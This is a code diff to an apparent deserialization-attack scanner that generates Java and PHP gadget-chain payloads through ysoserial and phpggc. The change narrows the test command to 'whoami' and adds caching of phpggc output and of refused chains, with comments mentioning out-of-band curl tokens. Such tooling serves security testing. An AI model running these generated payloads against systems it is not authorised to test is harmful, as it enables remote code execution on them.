@@ -32,7 +32,11 @@ class PayloadMutation:
 
     YSOSERIAL_PATH = get_tool_path("ysoserial")
 
-    TEST_COMMANDS = ["id", "whoami", "hostname"]
+    # One local test command for every language (2026-11-30, user-approved; PHP did this first).
+    # The oracle never reads command output (status/length/content diff + gadget-exception
+    # markers only), so id/whoami/hostname gave the same signal at 3x the requests. `whoami`
+    # is the one that exists on Linux, macOS AND Windows (`id` is missing on Windows targets).
+    TEST_COMMANDS = ["whoami"]
 
     JAVA_CHAIN_MAP = {
         "CommonsCollections": [ 
@@ -518,7 +522,7 @@ class PayloadMutation:
         "unlink"
     }
 
-    PHP_TEST_COMMANDS = ["whoami"]
+    PHP_TEST_COMMANDS = TEST_COMMANDS   # same single command as every other language
     
     
     def _get_php_version(self) -> str:
@@ -559,13 +563,42 @@ class PayloadMutation:
         return results
     
     
+    # Memoization shared by EVERY PayloadMutation instance (one instance is built per vector, so a
+    # per-instance cache would never hit). phpggc's output depends only on (chain, function,
+    # command) — never on the request — so the same gadget string is reused across vectors; the
+    # per-vector part (location/name/url via _make_payload, injection by the replayer) is still
+    # done for each vector. Caches only the raw base64 string, never the _make_payload dict.
+    # Lives in process memory only: one CLI run, or the whole lifetime of `serve` (restart it
+    # after swapping the phpggc folder). Target responses / OOB hits are never cached.
+    _PHPGGC_OK: dict[tuple[str, str, str], str] = {}   # (chain, function, command) -> payload
+    _PHPGGC_REJECTED: set[tuple[str, str]] = set()     # (chain, function) phpggc refused
+
+    @classmethod
+    def clear_phpggc_cache(cls) -> None:
+        cls._PHPGGC_OK.clear()
+        cls._PHPGGC_REJECTED.clear()
+
     def _run_phpggc(self, chain: str,type:str, command: str) -> str | None:
+        # A rejection is keyed WITHOUT the command: phpggc refuses a (chain, function) pair for its
+        # argument shape, not the command text — e.g. Symfony/RCE1 is type "RCE: Command" and takes
+        # only <command>, so `<chain> <function> <command>` fails for whoami and curl alike. Keying
+        # on the command would retry it for every OOB token.
+        if (chain, type) in self._PHPGGC_REJECTED:
+            return None
+        cached = self._PHPGGC_OK.get((chain, type, command))
+        if cached is not None:
+            return cached
         try:
             cmd   = ["php"]  + [self.PHPGGC_PATH, chain,type, command,"-b"]
             result = subprocess.run(cmd, capture_output=True, timeout=15)
 
             if result.returncode == 0 and result.stdout:
-                return result.stdout.decode().strip()
+                payload = result.stdout.decode().strip()
+                self._PHPGGC_OK[(chain, type, command)] = payload
+                return payload
+            if result.returncode != 0:
+                self._PHPGGC_REJECTED.add((chain, type))
+            # Timeouts / missing php (handled below) are NOT cached: possibly transient.
             return None
         except subprocess.TimeoutExpired:
             print(f"[!] Timeout: {chain}")
